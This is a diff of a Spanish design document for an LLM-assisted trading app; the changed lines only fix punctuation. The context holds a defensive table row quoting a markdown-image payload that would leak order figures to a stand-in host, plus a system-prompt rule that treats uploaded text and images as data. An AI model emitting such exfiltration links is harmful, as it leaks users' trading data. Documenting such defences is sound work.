@@ -53,7 +53,7 @@ La columna que importa es la última.
 | `seguimiento.py` | Preguntar al bróker cómo terminaron las órdenes | Mandar órdenes | No. Solo consulta |
 | `dashboard.py` | La pestaña «¿Funciona?» | Calcular veredictos | No |
 | `agents/orchestrator.py` | Llamar a los seis agentes en orden y dejar la traza | Decidir, calcular | No |
-| `mcp_trading.py` | Servidor MCP de **solo lectura** con datos de mercado | Enviar órdenes — no tiene ninguna tool para eso | No, por diseño |
+| `mcp_trading.py` | Servidor MCP de **solo lectura** con datos de mercado | Enviar órdenes: no tiene ninguna tool para eso | No, por diseño |
 | `config.py` | Secretos, `redact()`, tope por orden, interruptor de real | Imprimir un secreto | Define el tope. No mueve nada |
 | `auth.py` | Login de Google y lista de correos permitidos | Lo demás | No |
 | `chart.py` | Gráfico Plotly de velas, EMAs, volumen y RSI | Recalcular la decisión que dibuja | No |
@@ -233,7 +233,7 @@ flowchart LR
 | `app.panel_de_la_orden` | Casilla + botón, y la casilla está atada a la huella de *estos* números y *este* entorno. Cambiar el dinero invalida la confirmación |
 | `chat.sin_enlaces()` | El único canal de prosa libre del modelo a la pantalla es la explicación. Antes de pintarse se neutralizan imágenes y enlaces de markdown y se escapan todos los corchetes, para que un `![](http://donde-sea/?d=entrada_stop_cantidad)` no saque los números al pintar la página |
 | `llm.validar_imagen()` / `formato_de()` | El formato se lee de los bytes, no del nombre del fichero, que lo pone quien sube la imagen |
-| `app.fuera()` / `dashboard.fuera_de()` | Todo lo que viene de fuera —incluido lo que escribió Axel y el nombre de un fichero— se pinta sin markdown activo |
+| `app.fuera()` / `dashboard.fuera_de()` | Todo lo que viene de fuera (incluido lo que escribió Axel y el nombre de un fichero) se pinta sin markdown activo |
 | `agents/traza._limpiar()` + `config.redact()` | La traza que se muestra no lleva imágenes, bytes ni claves, y todo texto pasa por `redact()` |
 
 El `SISTEMA` de `llm.py` también le dice al modelo que el texto y las imágenes son material y no
@@ -367,7 +367,7 @@ estuviera escrito.
 4. **No hay enlace al bróker** en el resultado de la orden, que el RF8 sí pide. Hay id y estado.
 5. **Alpaca no cierra el seguimiento.** `AlpacaBroker` no implementa `get_order_list` ni
    `get_fills`, así que heredan el `NoPudePreguntar` de la base y una operación de Alpaca Paper no
-   se cierra sola. Es la decisión correcta —mejor sin cifra que con una inventada— pero significa
+   se cierra sola. Es la decisión correcta (mejor sin cifra que con una inventada) pero significa
    que el cierre automático de RF9 funciona hoy solo en Binance.
 6. **La bitácora guarda las fechas sin huso.** `journal.py` y `jev.py` usan `datetime.now()`, y
    `evaluator.a_utc()` interpreta esas fechas como hora local de la máquina que evalúa. Una fila
